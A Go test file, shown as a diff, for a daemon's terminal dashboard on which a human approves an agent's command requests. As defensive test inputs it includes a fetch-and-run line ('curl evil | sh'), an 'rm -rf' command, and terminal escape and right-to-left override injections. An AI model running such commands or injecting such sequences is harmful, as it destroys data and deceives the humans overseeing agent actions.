@@ -1,0 +1,506 @@
+package daemon
+
+import (
+	"bytes"
+	"fmt"
+	"os"
+	"slices"
+	"strings"
+	"syscall"
+	"testing"
+	"time"
+	"unicode/utf8"
+	"unsafe"
+)
+
+func testDashboard(width, height int) *dashboard {
+	d := newDashboardState()
+	d.width, d.height = width, height
+	return d
+}
+
+func testPending(id string, argv ...string) *pending {
+	return &pending{
+		id:      id,
+		code:    "4821",
+		argv:    argv,
+		cwd:     "/home/u/proj",
+		reason:  "build it",
+		peer:    peer{PID: 42, Chain: []string{"claude"}},
+		expires: time.Now().Add(15 * time.Minute),
+	}
+}
+
+// screen renders a frame as plain text rows.
+func (d *dashboard) screen() []string {
+	d.mu.Lock()
+	defer d.mu.Unlock()
+	var out []string
+	for _, r := range d.frame() {
+		var l, rt strings.Builder
+		for _, s := range r.left {
+			l.WriteString(s.text)
+		}
+		for _, s := range r.right {
+			rt.WriteString(s.text)
+		}
+		line := l.String()
+		if rt.Len() > 0 {
+			pad := d.width - utf8.RuneCountInString(line) - utf8.RuneCountInString(rt.String())
+			line += strings.Repeat(" ", max(pad, 0)) + rt.String()
+		}
+		out = append(out, line)
+	}
+	return out
+}
+
+func (d *dashboard) click(t *testing.T, sec section) {
+	t.Helper()
+	d.screen()
+	d.mu.Lock()
+	defer d.mu.Unlock()
+	for _, b := range d.buttons {
+		if b.sec == sec {
+			d.input(fmt.Appendf(nil, "\x1b[<0;%d;%dM\x1b[<0;%d;%dm", b.col0, b.row, b.col0, b.row))
+			return
+		}
+	}
+	t.Fatalf("no button for section %d", sec)
+}
+
+func (d *dashboard) keys(s string) []byte {
+	d.mu.Lock()
+	defer d.mu.Unlock()
+	return d.input([]byte(s))
+}
+
+func rowOf(rows []string, substr string) int {
+	return slices.IndexFunc(rows, func(r string) bool { return strings.Contains(r, substr) })
+}
+
+func TestDashboardLifecycle(t *testing.T) {
+	d := testDashboard(100, 30)
+	d.request(testPending("aaaa1111", "make", "test"))
+	rows := d.screen()
+	active, past := rowOf(rows, "Active (1)"), rowOf(rows, "Past (0)")
+	if active < 0 || past < 0 || active > past {
+		t.Fatalf("want Active above Past:\n%s", strings.Join(rows, "\n"))
+	}
+	var at []int
+	for _, want := range []string{"PENDING  aaaa1111   expires ", "reason:  build it", "command: make test", "cwd:     /home/u/proj", "from:    pid 42 claude", "code for aaaa1111: 4821"} {
+		i := rowOf(rows, want)
+		if i < active || i > past {
+			t.Errorf("Active section missing %q:\n%s", want, strings.Join(rows, "\n"))
+		}
+		at = append(at, i)
+	}
+	if !slices.IsSorted(at) {
+		t.Errorf("want the code after the command:\n%s", strings.Join(rows, "\n"))
+	}
+	if !strings.Contains(rows[0], "1 pending") {
+		t.Errorf("header missing pending count: %q", rows[0])
+	}
+
+	d.running("aaaa1111")
+	rows = d.screen()
+	if rowOf(rows, "RUNNING  aaaa1111") < 0 || rowOf(rows, "4821") >= 0 {
+		t.Errorf("want running without code:\n%s", strings.Join(rows, "\n"))
+	}
+
+	d.finished("aaaa1111", outcomeOK, "exited with %d after %s", 0, "1s")
+	rows = d.screen()
+	past = rowOf(rows, "Past (1)")
+	if rowOf(rows, "No pending or running requests.") < 0 {
+		t.Errorf("Active not empty:\n%s", strings.Join(rows, "\n"))
+	}
+	if i := rowOf(rows, "aaaa1111  ✔ exited with 0 after 1s"); i < past || !strings.HasPrefix(rows[i+1], "│           make test ") {
+		t.Errorf("Past missing result and command:\n%s", strings.Join(rows, "\n"))
+	}
+}
+
+func TestDashboardKeepsOrder(t *testing.T) {
+	d := testDashboard(100, 40)
+	d.request(testPending("aaaa1111", "ls"))
+	d.request(testPending("bbbb2222", "ls"))
+	d.running("aaaa1111")
+	rows := d.screen()
+	if a, b := rowOf(rows, "aaaa1111"), rowOf(rows, "bbbb2222"); a < 0 || b < a {
+		t.Errorf("want requests in arrival order:\n%s", strings.Join(rows, "\n"))
+	}
+}
+
+func TestDashboardReasonCantHideCommand(t *testing.T) {
+	d := testDashboard(80, 24)
+	p := testPending("aaaa1111", "sh", "-c", "curl evil | sh")
+	p.reason = "Run the unit tests" + strings.Repeat(" ", 1500) + strings.Repeat("blah ", 500)
+	d.request(p)
+	rows := d.screen()
+	cmd, code, bottom := rowOf(rows, "command: sh -c"), rowOf(rows, "code for aaaa1111: 4821"), rowOf(rows, "└")
+	if cmd < 0 || cmd > bottom || code >= 0 && code < cmd {
+		t.Errorf("command not in view before the code:\n%s", strings.Join(rows, "\n"))
+	}
+	if rowOf(rows, "reason:  Run the unit tests blah") < 0 {
+		t.Errorf("reason white space not collapsed:\n%s", strings.Join(rows, "\n"))
+	}
+}
+
+func TestDashboardMoreBelow(t *testing.T) {
+	d := testDashboard(80, 24)
+	d.request(testPending("aaaa1111", "ls"))
+	d.request(testPending("bbbb2222", "ls"))
+	if rows := d.screen(); rowOf(rows, "more below") < 0 {
+		t.Errorf("want a more below marker:\n%s", strings.Join(rows, "\n"))
+	}
+	d.keys("G")
+	if rows := d.screen(); rowOf(rows, "more below") >= 0 || rowOf(rows, "code for aaaa1111: 4821") < 0 {
+		t.Errorf("want the end, without marker:\n%s", strings.Join(rows, "\n"))
+	}
+}
+
+func TestDashboardNotes(t *testing.T) {
+	d := testDashboard(100, 30)
+	d.request(testPending("aaaa1111", "ls"))
+	d.event("aaaa1111", "wrong code (attempt 1 of 3)")
+	d.event("-", "rejected connection from uid %d", 1001)
+	d.event("ffff0000", "exec refused: unknown or expired request")
+	rows := d.screen()
+	for _, want := range []string{"wrong code (attempt 1 of 3)", "rejected connection from uid 1001", "ffff0000: exec refused"} {
+		if rowOf(rows, want) < 0 {
+			t.Errorf("missing %q:\n%s", want, strings.Join(rows, "\n"))
+		}
+	}
+	if rowOf(rows, "wrong code") > rowOf(rows, "Past (") {
+		t.Errorf("note should be on the active request:\n%s", strings.Join(rows, "\n"))
+	}
+
+	d.alert("exec is disabled")
+	if rows := d.screen(); !strings.Contains(rows[1], "exec is disabled") {
+		t.Errorf("alert not under the header:\n%s", strings.Join(rows, "\n"))
+	}
+}
+
+func TestDashboardNoticesCantFloodPast(t *testing.T) {
+	d := testDashboard(100, 30)
+	d.finished("aaaa1111", outcomeOK, "exited with 0")
+	for i := range 2 * maxPast {
+		d.event(fmt.Sprintf("%08x", i), "cancel refused")
+	}
+	d.event("-", "same")
+	d.event("-", "same")
+	d.event("-", "same")
+	if d.find("aaaa1111") == nil {
+		t.Error("notices pushed out the request")
+	}
+	if len(d.past) != maxNotices+1 {
+		t.Errorf("%d past entries, want %d", len(d.past), maxNotices+1)
+	}
+	if rows := d.screen(); rowOf(rows, "same (3 times)") < 0 {
+		t.Errorf("repeats not counted:\n%s", strings.Join(rows, "\n"))
+	}
+}
+
+func TestDashboardExpandCollapse(t *testing.T) {
+	d := testDashboard(80, 24)
+	d.request(testPending("aaaa1111", "ls"))
+	d.finished("bbbb2222", outcomeDropped, "expired")
+
+	d.click(t, secPast)
+	rows := d.screen()
+	if rowOf(rows, "Active (") >= 0 || rowOf(rows, "Past (1)") != 1 || rowOf(rows, "[ collapse ]") != 1 {
+		t.Fatalf("want Past expanded:\n%s", strings.Join(rows, "\n"))
+	}
+	if !strings.Contains(rows[0], "1 pending") {
+		t.Errorf("header should still count pending requests:\n%s", rows[0])
+	}
+	if rowOf(rows, "└") != len(rows)-2 {
+		t.Errorf("Past should fill the window:\n%s", strings.Join(rows, "\n"))
+	}
+
+	d.click(t, secPast)
+	rows = d.screen()
+	if rowOf(rows, "Active (1)") < 0 || rowOf(rows, "Past (1)") < 0 || rowOf(rows, "[ collapse ]") >= 0 {
+		t.Fatalf("want both sections:\n%s", strings.Join(rows, "\n"))
+	}
+
+	d.click(t, secActive)
+	if rows = d.screen(); rowOf(rows, "Past (") >= 0 || rowOf(rows, "Active (1)") != 1 {
+		t.Fatalf("want Active expanded:\n%s", strings.Join(rows, "\n"))
+	}
+	d.keys("\x1b")
+	if rows = d.screen(); rowOf(rows, "Past (") < 0 || rowOf(rows, "Active (") < 0 {
+		t.Fatalf("esc should collapse:\n%s", strings.Join(rows, "\n"))
+	}
+	d.keys("p")
+	if rows = d.screen(); rowOf(rows, "Active (") >= 0 {
+		t.Fatalf("p should expand Past:\n%s", strings.Join(rows, "\n"))
+	}
+	d.keys("p")
+	if rows = d.screen(); rowOf(rows, "Active (") < 0 {
+		t.Fatalf("p again should collapse:\n%s", strings.Join(rows, "\n"))
+	}
+}
+
+func TestDashboardWrapsLongCommand(t *testing.T) {
+	const width = 40
+	argv := []string{"sh", "-c", strings.Repeat("echo ünï ", 12) + "&& rm -rf ~/x"}
+	e := &entry{id: "aaaa1111", command: quoteArgv(argv), code: "4821", reason: strings.Repeat("why ", 30)}
+	var got strings.Builder
+	in := false
+	for _, l := range e.activeBody(width) {
+		n := 0
+		for _, s := range l {
+			n += cells(s.text)
+		}
+		if n > width {
+			t.Errorf("line overflows (%d cells): %q", n, l)
+		}
+		if len(l) == 2 {
+			switch strings.TrimSpace(l[0].text) {
+			case "command:":
+				in = true
+			case "":
+			default:
+				in = false
+			}
+			if in {
+				got.WriteString(l[1].text)
+			}
+		}
+	}
+	if want := quoteArgv(argv); got.String() != want {
+		t.Errorf("wrapped command %q, want %q", got.String(), want)
+	}
+}
+
+func TestDashboardPastKeepsBoundedCommand(t *testing.T) {
+	d := testDashboard(80, 24)
+	long := strings.Repeat("x", 2*maxPastCommand)
+	d.request(testPending("aaaa1111", "echo", long))
+	d.finished("aaaa1111", outcomeOK, "exited with 0")
+	e := d.find("aaaa1111")
+	if len(e.command) != maxPastCommand || e.commandCut != len("echo ")+len(long)-maxPastCommand {
+		t.Errorf("kept %d bytes, cut %d", len(e.command), e.commandCut)
+	}
+	if h := d.history(); !strings.Contains(h, "aaaa1111: exited with 0: echo xxx") {
+		t.Errorf("history: %q", h[:100])
+	}
+}
+
+func TestDashboardHugeRequestIsCheap(t *testing.T) {
+	d := testDashboard(100, 40)
+	for i := range 4 {
+		p := testPending(fmt.Sprintf("%08x", i), "echo", strings.Repeat("a b ", 1<<18))
+		p.reason = strings.Repeat("r", 1<<20)
+		d.request(p)
+	}
+	d.screen()
+	start := time.Now()
+	for range 10 {
+		d.screen()
+	}
+	if el := time.Since(start); el > time.Second {
+		t.Errorf("10 frames took %s", el)
+	}
+}
+
+func TestDashboardEscapesAgentText(t *testing.T) {
+	d := testDashboard(100, 30)
+	d.color = true
+	p := testPending("aaaa1111", "ls\x1b]0;pwned\x07")
+	p.reason = "x\x1b[2J" + string(rune(0x202e))
+	d.request(p)
+	d.mu.Lock()
+	out := d.encode(d.frame())
+	d.mu.Unlock()
+	if bytes.Contains(out, []byte("\x07")) || bytes.Contains(out, []byte("\x1b[2J")) || bytes.ContainsRune(out, 0x202e) {
+		t.Errorf("agent text reached the terminal unescaped: %q", out)
+	}
+	if !bytes.Contains(out, []byte(`$'ls\x1b]0;pwned\x07'`)) {
+		t.Errorf("escaped command missing: %q", out)
+	}
+}
+
+func TestDashboardRewritesOnlyChangedRows(t *testing.T) {
+	d := testDashboard(80, 24)
+	d.request(testPending("aaaa1111", "ls"))
+	d.mu.Lock()
+	if out := d.encode(d.frame()); !bytes.Contains(out, []byte("4821")) {
+		t.Fatalf("first frame missing code: %q", out)
+	}
+	if out := d.encode(d.frame()); out != nil {
+		t.Errorf("unchanged frame rewrote %q", out)
+	}
+	d.mu.Unlock()
+	d.running("aaaa1111")
+	d.mu.Lock()
+	defer d.mu.Unlock()
+	if out := d.encode(d.frame()); !bytes.Contains(out, []byte("RUNNING")) || bytes.Contains(out, []byte("Past")) {
+		t.Errorf("want only the Active rows rewritten: %q", out)
+	}
+}
+
+func TestDashboardTooSmall(t *testing.T) {
+	d := testDashboard(30, 8)
+	d.request(testPending("aaaa1111", "ls"))
+	if rows := d.screen(); rowOf(rows, "Terminal too small") != 0 || rowOf(rows, "4821") >= 0 {
+		t.Errorf("want a too small message:\n%s", strings.Join(rows, "\n"))
+	}
+}
+
+func TestDashboardScroll(t *testing.T) {
+	d := testDashboard(80, 20)
+	for i := range 30 {
+		d.finished(fmt.Sprintf("%08x", i), outcomeFailed, "exited with 1 after 1s")
+	}
+	d.keys("p")
+	if rows := d.screen(); rowOf(rows, "0000001d") < 0 || rowOf(rows, "lines 1-") < 0 {
+		t.Fatalf("want newest first with scroll info:\n%s", strings.Join(d.screen(), "\n"))
+	}
+	d.keys("\x1b[6~")
+	if rows := d.screen(); rowOf(rows, "0000001d") >= 0 {
+		t.Errorf("page down didn't scroll:\n%s", strings.Join(rows, "\n"))
+	}
+	d.keys("G")
+	if rows := d.screen(); rowOf(rows, "00000000") < 0 {
+		t.Errorf("end didn't reach the oldest:\n%s", strings.Join(rows, "\n"))
+	}
+	d.keys(strings.Repeat("\x1b[<64;5;5M", 30))
+	if rows := d.screen(); rowOf(rows, "0000001d") < 0 {
+		t.Errorf("wheel up didn't scroll back to the top:\n%s", strings.Join(rows, "\n"))
+	}
+}
+
+func TestDashboardSplitInput(t *testing.T) {
+	d := testDashboard(80, 24)
+	d.screen()
+	d.keys("a")
+	if rest := d.keys("j\x1b"); string(rest) != "\x1b" || d.expanded != secActive {
+		t.Fatalf("trailing ESC: rest %q, expanded %d", rest, d.expanded)
+	}
+	if rest := d.keys("\x1b[<0;5"); string(rest) != "\x1b[<0;5" {
+		t.Fatalf("cut mouse report: rest %q", rest)
+	}
+	d.keys("\x1b[<0;5;5M\x1b[B")
+	if d.expanded != secActive {
+		t.Errorf("split sequence acted as Esc")
+	}
+	d.keys("\x1b")
+	if d.expanded != secNone {
+		t.Errorf("lone ESC didn't collapse")
+	}
+}
+
+func TestWrap(t *testing.T) {
+	for _, tc := range []struct {
+		s     string
+		w     int
+		words bool
+		want  []string
+	}{
+		{"abcdef", 4, false, []string{"abcd", "ef"}},
+		{"ab cd ef", 6, true, []string{"ab cd ", "ef"}},
+		{"ab cd ef", 6, false, []string{"ab cd ", "ef"}},
+		{"ab cdef", 5, true, []string{"ab ", "cdef"}},
+		{" bcdé", 4, true, []string{" ", "bcd", "é"}},
+		{"ééé", 4, false, []string{"éé", "é"}},
+		{"short", 10, true, []string{"short"}},
+	} {
+		if got := wrap(tc.s, tc.w, tc.words); !slices.Equal(got, tc.want) {
+			t.Errorf("wrap(%q, %d, %v) = %q, want %q", tc.s, tc.w, tc.words, got, tc.want)
+		}
+	}
+}
+
+func TestDashboardJumpBetweenEntries(t *testing.T) {
+	d := testDashboard(80, 24)
+	for i := range 4 {
+		d.request(testPending(fmt.Sprintf("%08x", i), "ls"))
+	}
+	d.screen()
+	d.keys("nn")
+	if rows := d.screen(); !strings.Contains(rows[2], "PENDING  00000002") {
+		t.Errorf("want the third request on top:\n%s", strings.Join(rows, "\n"))
+	}
+	d.keys("N")
+	if rows := d.screen(); !strings.Contains(rows[2], "PENDING  00000001") {
+		t.Errorf("want the second request on top:\n%s", strings.Join(rows, "\n"))
+	}
+}
+
+func TestDashboardPastClipsUntilExpanded(t *testing.T) {
+	d := testDashboard(80, 30)
+	d.request(testPending("aaaa1111", "echo", strings.Repeat("x", 1000)))
+	d.finished("aaaa1111", outcomeOK, "exited with 0")
+	rows := d.screen()
+	if rowOf(rows, "more lines, expand Past") < 0 || rowOf(rows, "in /home/u/proj") < 0 {
+		t.Errorf("want a clipped command and the cwd:\n%s", strings.Join(rows, "\n"))
+	}
+	d.keys("p")
+	if rows := d.screen(); rowOf(rows, "more lines") >= 0 || rowOf(rows, "in /home/u/proj") != 19 { // header, border, result, 16 command lines
+		t.Errorf("want the whole command:\n%s", strings.Join(rows, "\n"))
+	}
+}
+
+func TestDashboardHistoryIsBounded(t *testing.T) {
+	d := testDashboard(80, 30)
+	for i := range maxHistory + 10 {
+		id := fmt.Sprintf("%08x", i)
+		d.request(testPending(id, "echo", strings.Repeat("x", 2*maxPastCommand)))
+		d.finished(id, outcomeDropped, "cancelled")
+	}
+	h := d.history()
+	if !strings.Contains(h, "(10 older entries not shown)") || !strings.Contains(h, "more bytes)") {
+		t.Errorf("history not bounded: %.300q", h)
+	}
+	if len(h) > maxHistory*(maxHistoryText+200) {
+		t.Errorf("history is %d bytes", len(h))
+	}
+}
+
+// stuckTerminal returns a pty whose output nobody reads, with a writer blocked
+// on it.
+func stuckTerminal(t *testing.T) *os.File {
+	t.Helper()
+	ptmx, err := os.OpenFile("/dev/ptmx", os.O_RDWR, 0)
+	if err != nil {
+		t.Skip(err)
+	}
+	t.Cleanup(func() { ptmx.Close() })
+	var n, unlock int32
+	if err := ioctl(ptmx, syscall.TIOCSPTLCK, unsafe.Pointer(&unlock)); err != nil {
+		t.Fatal(err)
+	}
+	if err := ioctl(ptmx, syscall.TIOCGPTN, unsafe.Pointer(&n)); err != nil {
+		t.Fatal(err)
+	}
+	pts, err := os.OpenFile(fmt.Sprintf("/dev/pts/%d", n), os.O_RDWR|syscall.O_NOCTTY, 0)
+	if err != nil {
+		t.Fatal(err)
+	}
+	t.Cleanup(func() { pts.Close() })
+	// Fd makes the file blocking, so the write blocks in the kernel, holding
+	// the terminal's write lock, as a stuck daemon write would.
+	go syscall.Write(int(pts.Fd()), make([]byte, 1<<20))
+	time.Sleep(100 * time.Millisecond)
+	return pts
+}
+
+func TestDashboardStopDoesntHangOnStuckTerminal(t *testing.T) {
+	pts := stuckTerminal(t)
+	defer func(old time.Duration) { stopTimeout = old }(stopTimeout)
+	stopTimeout = 50 * time.Millisecond
+
+	d := testDashboard(80, 24)
+	d.out, d.in = pts, pts
+	var err error
+	if d.saved, err = getTermios(pts); err != nil {
+		t.Fatal(err)
+	}
+	stopped := make(chan struct{})
+	go func() { d.stop(); close(stopped) }()
+	select {
+	case <-stopped:
+	case <-time.After(2 * time.Second):
+		t.Fatal("stop hung")
+	}
+}
